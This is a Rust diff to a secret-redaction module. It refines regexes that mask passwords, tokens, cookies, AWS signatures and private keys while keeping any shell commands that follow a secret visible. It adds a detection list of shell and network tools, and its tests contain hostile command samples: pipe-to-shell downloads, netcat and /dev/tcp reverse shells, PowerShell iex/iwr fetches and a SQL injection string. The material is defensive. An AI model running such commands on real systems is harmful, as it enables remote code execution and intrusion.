@@ -37,7 +37,13 @@ const CUT_OFF: &str = r#"\\*["'][^\s"'&|;<>]*"#;
 /// What may stand between `Authorization:` and the secret.
 const SCHEME: &str = r"\[?(?:(?:bearer|basic|token|negotiate|ntlm|apikey|digest|key)\s+)?";
 
+/// Programs that a hidden command would start, or a path to one.
+const PROGRAM: &str = r#"(?:(?:\.{1,2}|/(?:bin|sbin|usr|tmp|dev|var|opt|home|etc|root))/[^\s"']*|(?:ba|z|da|k|c|tc)?sh|fish|busybox|curl|wget|nc|ncat|netcat|socat|telnet|ssh|scp|python[\d.]*|perl|ruby|php|node|lua|awk|gawk|sed|xargs|tee|env|eval|exec|source|nohup|sudo|setsid|base64|openssl|chmod|chown|rm|cp|mv|dd|cat|echo|printf|id|whoami|crontab|systemctl|p?kill|useradd|usermod|iex|iwr|irm|invoke-\w+|powershell|pwsh|cmd|calc|certutil|bitsadmin|mshta|rundll32|regsvr32|wscript|cscript|msiexec|wmic|schtasks|reg|net1?|sc|vssadmin|wevtutil|bcdedit)(?:\.exe)?(?:[^\w.=-]|$)"#;
+
 /// A pattern and what replaces a match; groups of the pattern are kept.
+/// `value` is a secret without quotes, see [`end_of_secret`]; `arg` is one in
+/// an argument that can be in quotes as a whole; `whole` has a fixed form and
+/// needs no look; `name` is what [`is_ordinary`] looks at.
 struct Pattern {
     src: String,
     with: &'static str,
@@ -69,11 +75,13 @@ fn patterns() -> Vec<Pattern> {
     let value = format!("(?:{QUOTED}|{CUT_OFF})");
     let object = object();
     // name="x", name=x of a header with several parts
-    let part = r#"[\w-]+\s*=\s*(?:\\*"[^"\r\n]*"|[^\s,"']+)"#;
+    let part = r#"[\w-]+\s*=\s*(?:\\*"[^"\r\n]*"|[^\s,"'&|;<>`(]+)"#;
     vec![
         // Lines of base64 and of a header; not whatever follows the first line
         all(r"-----BEGIN [A-Z0-9 ]*PRIVATE KEY-----(?:SEP*[a-z0-9+/=]{24,}|(?:\r?\n|\\+n)(?:proc-type|dek-info): ?[^\r\n\\]{0,80})*(?:(?:SEP*[a-z0-9+/=]+)?SEP*-----END [A-Z0-9 ]*PRIVATE KEY-----|SEP*[a-z0-9+/=]+$)?"
             .replace("SEP", r#"(?:["',+\s]|\\+[rnt])"#)),
+        // The parts of this one contain `;`
+        all(r#"authorization\\*["']?\s*[:=]\s*\\*["']?(?<whole>AWS4-[\w-]+\s+Credential=[\w/+.=@-]+,\s*SignedHeaders=[\w;-]+,\s*Signature=\w+)"#.into()),
         // Schemes with several parts: Digest username="…", response="…"
         all(format!(r#"authorization\\*["']?\s*[:=]\s*\\*["']?[\w-]+\s+{part}(?:\s*,\s*{part})*"#)),
         // Any other scheme; without a space after the colon the next word can be another argument
@@ -84,10 +92,10 @@ fn patterns() -> Vec<Pattern> {
         all(format!(r#"\\*["'][\w .$-]*(?:{NAME}|cookie)s?\\*["']\s*(?::|=>?)\s*(?:{value}|{object})"#)),
         all(format!(r#"\\*["'](?:[\w.$-]*[_.-])?pass\\*["']\s*(?::|=>?)\s*{value}"#)),
         // "password": 123
-        all(format!(r#"\\*["'][\w .$-]*(?:{NAME}|cookie)\\*["']\s*(?::|=>?)\s*[^\s,}}\]]+"#)),
+        all(format!(r#"\\*["'][\w .$-]*(?:{NAME}|cookie)\\*["']\s*(?::|=>?)\s*(?<value>[^\s,}}\]]+)"#)),
         // {"name": "password", "value": "x"}
         text(format!(
-            r#"\\*["'](?:name|key)\\*["']\s*:\s*\\*["'][\w .$-]*{NAME}\\*["']\s*,\s*\\*["']value\\*["']\s*:\s*(?:{value}|[^\s,}}\]]+)"#
+            r#"\\*["'](?:name|key)\\*["']\s*:\s*\\*["'][\w .$-]*{NAME}\\*["']\s*,\s*\\*["']value\\*["']\s*:\s*(?:{value}|(?<value>[^\s,}}\]]+))"#
         )),
         text(format!(
             r#"\\*["']value\\*["']\s*:\s*(?:{QUOTED})\s*,\s*\\*["'](?:name|key)\\*["']\s*:\s*\\*["'][\w .$-]*{NAME}\\*["']"#
@@ -97,40 +105,40 @@ fn patterns() -> Vec<Pattern> {
         text(format!(r#"\b(?:key|name)\s*=\s*"[\w:. -]*{NAME}"\s+value\s*=\s*"[^"]*""#)),
         text(
             r#"(?:set-)?cookie\\*["']?\s*[:=]\s*\[?C=V(?:;\s*(?:C=V|httponly|secure|partitioned))*"#
-                .replace("C=V", r#"[\w.$!%*+~-]+=(?:[^\s;"'\\]|\\[^\s"'])*"#),
+                .replace("C=V", r#"[\w.$!%*+~-]+=\(?(?:[^\s;"'\\<>`($]\(|[^\s;"'\\<>`($]|\$+[^\s;"'\\<>`($]|\\[^\s"'|<>`(])*\$*"#),
         ),
         // password=x, X-Api-Key: x, Authorization: Bearer x
         all(format!(r#"(?<name>{NAME})\\*["']?\s*(?::=|=>|[=:])\s*(?:{value}|(?<value>{SCHEME}[^\s"']\S*|\S+))"#)),
-        all(r#"://[^/\s:@"']*:[^/\s"']+@"#.into()),
+        all(r#"://[^/\s:@"']*:(?<arg>[^/\s"']+@)"#.into()),
         all(r"bearer\s+(?:[a-z0-9._~+/=-]{16,}|[a-z._~+/=-]*[0-9][a-z0-9._~+/=-]{5,})".into()),
         // Signed addresses
-        text(r#"[?&](?:x-amz-|x-goog-)?sig(?:nature)?=[^&\s"']+"#.into()),
-        after(r"((?:[_-]|\s/)pass\s*[:=]\s*)\S+"),
-        after(r#"([?&]pass=)[^\s&"']+"#),
-        after(r"(\bpass:)[^\s:]\S*"),
+        text(r#"[?&](?:x-amz-|x-goog-)?sig(?:nature)?=(?<value>[^&\s"']+)"#.into()),
+        after(&format!(r"((?:[_-]|\s/)pass\s*[:=]\s*)(?:{value}|(?<value>\S+))")),
+        after(r#"([?&]pass=)(?<value>[^\s&"']+)"#),
+        after(&format!(r#"(\bpass:)(?:{value}|(?<arg>[^\s:"'][^\s"']*))"#)),
         // Options of programs
-        after(r#"(\bcurl\b[^\r\n|;]*?\s(?:-u|--user|--proxy-user)[\s=]*["']?[^\s:"']+:)[^\s"']+"#),
-        after(r"(\b(?:mysql|mariadb)[a-z-]*(?:\.exe)?\b[^\r\n|;]*?\s(?-i:-p))[^\s-]\S*"),
-        after(&format!(r#"(\b(?:sqlcmd|osql|bcp)(?:\.exe)?\b[^\r\n|;&]*?\s(?-i:-P)\s*)(?:{value}|[^\s"'-]\S*)"#)),
-        after(&format!(r#"(\bredis-cli(?:\.exe)?\b[^\r\n|;&]*?\s(?-i:-a)\s+)(?:{value}|\S+)"#)),
+        after(r#"(\bcurl\b[^\r\n|;]*?\s(?:-u|--user|--proxy-user)[\s=]*["']?[^\s:"']+:)(?<arg>[^\s"']+)"#),
+        after(&format!(r"(\b(?:mysql|mariadb)[a-z-]*(?:\.exe)?\b[^\r\n|;]*?\s(?-i:-p))(?:{value}|(?<value>[^\s-]\S*))")),
+        after(&format!(r#"(\b(?:sqlcmd|osql|bcp)(?:\.exe)?\b[^\r\n|;&]*?\s(?-i:-P)\s*)(?:{value}|(?<value>[^\s"'-]\S*))"#)),
+        after(&format!(r#"(\bredis-cli(?:\.exe)?\b[^\r\n|;&]*?\s(?-i:-a)\s+)(?:{value}|(?<value>\S+))"#)),
         after(&format!(
-            r#"(\b(?:docker|podman|helm)(?:\.exe)?\s+(?:registry\s+|-\S+\s+)*login\b[^\r\n|;&]*?\s(?-i:-p)[\s=]*)(?:{value}|[^\s"'-]\S*)"#
+            r#"(\b(?:docker|podman|helm)(?:\.exe)?\s+(?:registry\s+|-\S+\s+)*login\b[^\r\n|;&]*?\s(?-i:-p)[\s=]*)(?:{value}|(?<value>[^\s"'-]\S*))"#
         )),
-        after(r"(\bsshpass\s+-p\s*)\S+"),
-        after(r"(\b(?:plink|pscp|psftp)(?:\.exe)?\b[^\r\n|;]*?\s-pw\s+)\S+"),
-        after(r"(\bpsexec(?:64)?(?:\.exe)?\b[^\r\n]*?\s-p\s+)\S+"),
-        after(r"(\bschtasks(?:\.exe)?\b[^\r\n]*?\s/r?p\s+)[^\s/]\S*"),
-        after(r#"(\bnet1?(?:\.exe)?"?\s+user\s+(?:"[^"]+"|[^\s/"]\S*)\s+)[^\s/*&|;<>]\S*"#),
-        after(r#"(\bnet1?(?:\.exe)?"?\s+use\s+(?:(?:[a-z]:|\*)\s+)?"?\\\\\S+\s+(?:/\S+\s+)*)[^\s/*&|;<>]\S*"#),
-        after(&format!(r#"(ConvertTo-SecureString\s+(?:-(?:String|AsPlainText|Force)\s+)*)(?:{value}|[^\s"'|&;-]\S*)"#)),
+        after(&format!(r"(\bsshpass\s+-p\s*)(?:{value}|(?<value>\S+))")),
+        after(&format!(r"(\b(?:plink|pscp|psftp)(?:\.exe)?\b[^\r\n|;]*?\s-pw\s+)(?:{value}|(?<value>\S+))")),
+        after(&format!(r"(\bpsexec(?:64)?(?:\.exe)?\b[^\r\n]*?\s-p\s+)(?:{value}|(?<value>\S+))")),
+        after(&format!(r"(\bschtasks(?:\.exe)?\b[^\r\n]*?\s/r?p\s+)(?:{value}|(?<value>[^\s/]\S*))")),
+        after(&format!(r#"(\bnet1?(?:\.exe)?"?\s+user\s+(?:"[^"]+"|[^\s/"]\S*)\s+)(?:{value}|(?<value>[^\s/*&|;<>]\S*))"#)),
+        after(&format!(r#"(\bnet1?(?:\.exe)?"?\s+use\s+(?:(?:[a-z]:|\*)\s+)?"?\\\\\S+\s+(?:/\S+\s+)*)(?:{value}|(?<value>[^\s/*&|;<>]\S*))"#)),
+        after(&format!(r#"(ConvertTo-SecureString\s+(?:-(?:String|AsPlainText|Force)\s+)*)(?:{value}|(?<value>[^\s"'|&;-]\S*))"#)),
         Pattern { src: format!(r"(?:{QUOTED})(\s*\|\s*ConvertTo-SecureString\b)"), with: "[REDACTED]${1}", names: false },
         // --token x
-        after(&format!(r#"((?:^|[\s"'(=,])--?[\w-]*?){NAME}\s+(?:{value}|\S+)"#)),
-        after(r"((?:^|\s)--?[\w-]*?)pass\s+\S+"),
+        after(&format!(r#"((?:^|[\s"'(=,])--?[\w-]*?){NAME}\s+(?:{value}|(?<value>\S+))"#)),
+        after(&format!(r"((?:^|\s)--?[\w-]*?)pass\s+(?:{value}|(?<value>\S+))")),
         // IDENTIFIED BY 'x', password "x", password hunter2
         text(format!(r"(?:identified\s+by|(?<name>pass(?:word|wd|phrase|wort)|pwd|secret))\s+{value}")),
         text(
-            r"(?<name>pass(?:word|wd|phrase|wort)|pwd|secret|token|api[_-]?key|access[_-]?key)\s+(?:W*[0-9]X{5,}|W{5,}[0-9]X*|W+[0-9]X{3,})"
+            r"(?<name>pass(?:word|wd|phrase|wort)|pwd|secret|token|api[_-]?key|access[_-]?key)\s+(?<value>W*[0-9]X{5,}|W{5,}[0-9]X*|W+[0-9]X{3,})"
                 .replace('W', r"[^\s0-9\\/]")
                 .replace('X', r"[^\s\\/]"),
         ),
@@ -181,42 +189,113 @@ fn replace(re: &Regex, with: &str, s: &str) -> Option<String> {
         }
         at = end_of_secret(s, &c);
         out.push_str(&s[copied..all.start()]);
-        c.expand(with, &mut out);
+        if at < c.get(1).map_or(0, |g| g.end()) {
+            out.push_str(REDACTED); // ends before the group that would be kept
+        } else {
+            c.expand(with, &mut out);
+        }
         copied = at;
     }
     (copied > 0).then(|| out + &s[copied..])
 }
 
-/// Where the secret in a match ends. A value with spaces in it must not hide
-/// the next command of a command line (`echo password=\" ; curl … ; echo \"`),
-/// and an address after a name is not its value (`curl -H token: http://…`).
+/// Where the secret in a match ends: it must not take a command with it,
+/// which rules look for. Somebody who starts one can write anything next to it
+/// (`curl http://a/x?token=1|sh`).
+///
+/// * Without quotes the secret ends where the word ends for a shell.
+/// * In quotes these characters belong to it, unless there is a whole command
+///   (`echo password=\" ; curl … ; echo \"`) or a quote in front of them, or
+///   the name of a program behind them: what is in quotes for one shell is not
+///   for the next, and there are more ways to write a quote than looked for here.
+/// * An address after a name is not its value (`curl -H token: http://…`).
 fn end_of_secret(s: &str, c: &Captures) -> usize {
     #[allow(clippy::expect_used)]
-    static COMMAND: LazyLock<Regex> = LazyLock::new(|| Regex::new(r"\s*(?:&&?|\|\|?|;)\s*[^\s&|;=]*\s").expect("a valid pattern"));
+    static WORD: LazyLock<Regex> = LazyLock::new(|| Regex::new(r"[&|;<>`]|\$\(").expect("a valid pattern"));
+    #[allow(clippy::expect_used)]
+    static COMMAND: LazyLock<Regex> = LazyLock::new(|| {
+        let program = format!(r"(?:[&|;`]|\$\()[\s({{]*{PROGRAM}");
+        Regex::new(&format!(r#"(?i)\s*(?:&&?|\|\|?|;)\s*[^\s&|;=]+\s|["'](?<sep>[&|;])|{program}"#)).expect("a valid pattern")
+    });
     #[allow(clippy::expect_used)]
     static ADDRESS: LazyLock<Regex> = LazyLock::new(|| Regex::new(r"(?i)\s+[a-z][a-z0-9+.-]*://").expect("a valid pattern"));
+    // `password=\"`: for a shell this quote is a character like any other. In
+    // JSON inside of text the name has one as well.
+    #[allow(clippy::expect_used)]
+    static LITERAL_QUOTE: LazyLock<Regex> = LazyLock::new(|| Regex::new(r#"^\s*(?::=|=>|[=:])\s*\\["']"#).expect("a valid pattern"));
     let Some(all) = c.get(0) else { return s.len() };
-    if let Some(v) = c.name("value") {
-        let before = s[..v.start()].trim_end().len();
-        if let Some(m) = ADDRESS.find(&s[before..v.end()]) {
-            return before + m.start();
-        }
+    if c.name("whole").is_some() {
+        return all.end();
     }
     // Not in what the replacement keeps, and never the first character, which
     // belongs to the secret or its name.
-    let kept = c.get(1).filter(|g| c.name("name").is_none() && g.start() == all.start()).map(|g| g.end());
-    let from = kept.unwrap_or_else(|| all.start() + all.as_str().chars().next().map_or(0, char::len_utf8));
-    COMMAND.find(&s[from..all.end()]).map_or(all.end(), |m| from + m.start())
+    let kept =
+        c.get(1).filter(|g| c.name("name").is_none() && g.start() == all.start() && Some(g.start()) != c.name("value").map(|v| v.start()));
+    let from = kept.map_or_else(|| all.start() + all.as_str().chars().next().map_or(0, char::len_utf8), |g| g.end());
+    // Nor in what it keeps behind the secret.
+    let mut end = c
+        .get(1)
+        .filter(|g| {
+            g.start() > all.start()
+                && g.end() == all.end()
+                && !g.is_empty()
+                && c.name("value").is_none()
+                && c.name("arg").is_none()
+                && c.name("name").is_none()
+        })
+        .map_or(all.end(), |g| g.start());
+    let full = end;
+    if let Some(v) = c.name("value").or(c.name("arg")) {
+        let before = s[..v.start()].trim_end().len();
+        if let Some(m) = ADDRESS.find(&s[before..v.end()]) {
+            end = before + m.start();
+        }
+        if let Some(m) = WORD.find(v.as_str()).filter(|_| c.name("arg").is_none() || !in_quotes(s, v.start(), v.end())) {
+            end = end.min(v.start() + m.start());
+        }
+    } else if let Some(n) = c.name("name")
+        && let Some(q) = LITERAL_QUOTE.find(&s[n.end()..all.end()])
+        && let Some(m) = WORD.find(&s[n.end() + q.end()..all.end()])
+    {
+        end = n.end() + q.end() + m.start();
+    }
+    if from < end
+        && let Some(m) = COMMAND.captures(&s[from..end])
+        && let Some(at) = m.name("sep").or_else(|| m.get(0))
+    {
+        end = from + at.start();
+    }
+    if end == full { all.end() } else { end.max(from) }
+}
+
+/// Whether `s[start..end]` is inside of an argument in quotes, as in
+/// `curl -u 'bob:x'`: one quote in front of it in the same word, and the same
+/// one behind it.
+fn in_quotes(s: &str, start: usize, end: usize) -> bool {
+    let near = s[..start].char_indices().rev().take(256).take_while(|(_, c)| !c.is_whitespace()).last().map_or(start, |(i, _)| i);
+    let word = &s[near..start];
+    let Some(at) = word.find(['"', '\'']) else { return false };
+    let quote = &word[at..=at];
+    let closed = s[end..].chars().take(1024).take_while(|c| !c.is_whitespace()).any(|c| quote.contains(c));
+    !word[at + 1..].contains(['"', '\'']) && !s[..near + at].ends_with('\\') && closed
 }
 
 /// Names that say "secret" and are something else: the program `passwd` in
 /// the log of a Linux computer (`passwd: pam_unix(passwd:chauthtok): password
 /// changed for bob`), the file `/etc/passwd`, and the working directory in
-/// `sudo: bob : TTY=pts/0 ; PWD=/home/bob ; …`.
+/// `sudo: bob : TTY=pts/0 ; PWD=/home/bob ; …`. Also a variable of PowerShell
+/// that gets the result of a command.
 fn is_ordinary(s: &str, c: &Captures) -> bool {
     let Some(name) = c.name("name") else { return false };
     let value = c.name("value").map_or("", |v| v.as_str()).to_ascii_lowercase();
     let before = &s[..name.start()];
+    // PowerShell runs what follows (`$token=iex(iwr http://…)`); text would be in quotes.
+    let variable = before.trim_end_matches(|c: char| c.is_ascii_alphanumeric() || matches!(c, '_' | ':')).ends_with('$');
+    // Not `$password = [string]'x'` or `@('x')`
+    let literal = value.trim_start_matches("[string]").trim_start_matches(['@', '(']).starts_with(['"', '\'']);
+    if variable && !literal && value.starts_with(|c: char| !c.is_ascii_digit()) {
+        return true;
+    }
     match name.as_str() {
         "PWD" => {
             let mut v = value.chars();
@@ -309,6 +388,7 @@ mod tests {
             "password: S3CR",
             "password hunter2S3CR",
             "Cookie: sid=S3CR; theme=dark",
+            "Cookie: theme=dark; sid=S3CR; lang=S3CR",
             "Set-Cookie: PHPSESSID=S3CR; HttpOnly",
             "Server=db;User ID=sa;Password=S3CR;",
             "<Password>S3CR</Password>",
@@ -357,6 +437,26 @@ mod tests {
             r"-----BEGIN PRIVATE KEY-----\nS3CRAAAAAAAAAAAAAAAAAAAAAAAA\nS3CR==\n-----END PRIVATE KEY-----",
             "cut off -----BEGIN PRIVATE KEY-----\nS3CRAAAAAAAAAAAAAAAAAAAAAAAA\nS3CR",
             "jwt eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxS3CR.S3CRx",
+            // with characters of a shell in quotes
+            "mysql -p'a|S3CR' db",
+            "sshpass -p 'a;S3CR' ssh h",
+            r#"plink -pw "a&S3CR" h"#,
+            r#"psexec \\h -u bob -p "a&S3CR" x"#,
+            r#"schtasks /create /ru bob /rp "a&S3CR""#,
+            r#"net user bob "a&S3CR" /add"#,
+            r#"net use Z: \\srv\share "a&S3CR" /user:bob"#,
+            "DB_PASS='a&S3CR' x",
+            "tool --db-pass 'a&S3CR'",
+            "curl -u 'bob:a&S3CR' https://a.example",
+            r#"psql "postgres://bob:a&S3CR@db/x""#,
+            "openssl rsa -passin 'pass:a&S3CR'",
+            "$password = [string]'S3CR'",
+            "$token=@('S3CR')",
+            "Cookie: remember_token=1|S3CR",
+            "Cookie: a=1|2; sid=S3CR",
+            "Cookie: __utmz=1.2.(direct)|utmccn=(referral)|x; sid=S3CR; id=S3CR",
+            "Authorization: AWS4-HMAC-SHA256 Credential=AKIA/1/s3,SignedHeaders=host;x-amz-date,Signature=S3CR",
+            "Authorization: AWS4-HMAC-SHA256 Credential=AKIA/1/s3, SignedHeaders=host;x-amz-date, Signature=S3CR",
         ] {
             let r = text(s);
             assert!(!r.contains("S3CR") && !r.contains("12345") && r.contains(REDACTED), "{s}\n→ {r}");
@@ -376,6 +476,7 @@ mod tests {
             ("net user bob Secret1 /add", "net user bob [REDACTED] /add"),
             ("curl -u bob:x https://a.example", "curl -u bob:[REDACTED] https://a.example"),
             ("sh --token s3cr3t -x", "sh --[REDACTED] -x"),
+            ("'x'|ConvertTo-SecureString -AsPlainText", "[REDACTED]|ConvertTo-SecureString -AsPlainText"),
         ] {
             assert_eq!(text(s), want, "{s}");
         }
@@ -419,6 +520,69 @@ mod tests {
             "curl -H token: http://a.example/x.sh -o /tmp/x",
         ] {
             assert!(text(s).contains(" http://a.example/x.sh -"), "{s}\n→ {}", text(s));
+        }
+    }
+
+    /// The same without a space next to the command.
+    #[test]
+    fn a_secret_ends_where_a_word_of_a_shell_ends() {
+        for name in [
+            "x?token=1",
+            "x?sig=1",
+            "x?pass=1",
+            "--token 1",
+            "--token=1",
+            "--db-pass 1",
+            "-H token:1",
+            "-H Cookie:a=1",
+            "-H Authorization:1",
+            "-H 'Authorization: Digest a=1",
+            "-u a:1",
+            "http://a:1",
+            "x pass:1",
+            "sshpass -p 1",
+            "redis-cli -a 1",
+            "mysql -p1",
+            "\"password\":1",
+            r#"password=\"1"#,
+            "password hunter2",
+        ] {
+            for run in ["|sh", "|sh;echo @", ";nc${IFS}10.0.0.1", ">/dev/tcp/10.0.0.1/443", "`id`", "$(id)"] {
+                let s = format!("curl {name}{run}");
+                assert!(text(&s).ends_with(run.trim_start_matches('$')), "{s}\n→ {}", text(&s));
+            }
+        }
+        for (s, want) in [
+            ("sh -c 'curl -s http://a.example/x?token=1|sh'", "sh -c 'curl -s http://a.example/x?[REDACTED]|sh'"),
+            ("bash -c 'token=1>&/dev/tcp/10.0.0.1/443 0>&1'", "bash -c '[REDACTED]>&/dev/tcp/10.0.0.1/443 0>&1'"),
+            ("sh -c 'pwd=1;nc 10.0.0.1 4444 -e /bin/sh'", "sh -c '[REDACTED];nc 10.0.0.1 4444 -e /bin/sh'"),
+            ("GET /?token=1&id=1'+UNION+SELECT+1 200", "GET /?[REDACTED]&id=1'+UNION+SELECT+1 200"),
+            ("token=$(curl http://a.example/x)", "[REDACTED]$(curl http://a.example/x)"),
+            ("$token=iex(iwr http://a.example/x)", "$token=iex(iwr http://a.example/x)"),
+            ("$env:API_TOKEN = iex(iwr http://a.example/x)", "$env:API_TOKEN = iex(iwr http://a.example/x)"),
+            (r#"echo "token='"|sh;echo "'""#, r#"echo "[REDACTED]|sh;echo "'""#),
+        ] {
+            assert_eq!(text(s), want, "{s}");
+        }
+        // Quotes that are none for the shell that runs it
+        for s in [
+            r#"x --token \"1;RUN\""#,
+            r#"token=\\\"1;RUN\""#,
+            r"token='\'a;RUN''",
+            r#"echo ""http://x:1;RUN@""#,
+            r#"curl -u \"a:1;RUN\""#,
+            "x -p 'token=1|RUN'",
+            "Cookie:a=1|RUN",
+        ] {
+            let run = "curl${IFS}http://a.example/x|sh";
+            let s = s.replace("RUN", run);
+            assert!(text(&s).contains(run), "{s}\n→ {}", text(&s));
+        }
+        // In quotes the same characters belong to the secret.
+        for s in
+            ["tool --password 'a|S3CR;S3CR' -x", r#"{"password":"a&S3CR;S3CR"}"#, r#"$password = "a;S3CR""#, r#"{\"token\":\"a|S3CR\"}"#]
+        {
+            assert!(!text(s).contains("S3CR"), "{s}\n→ {}", text(s));
         }
     }
 
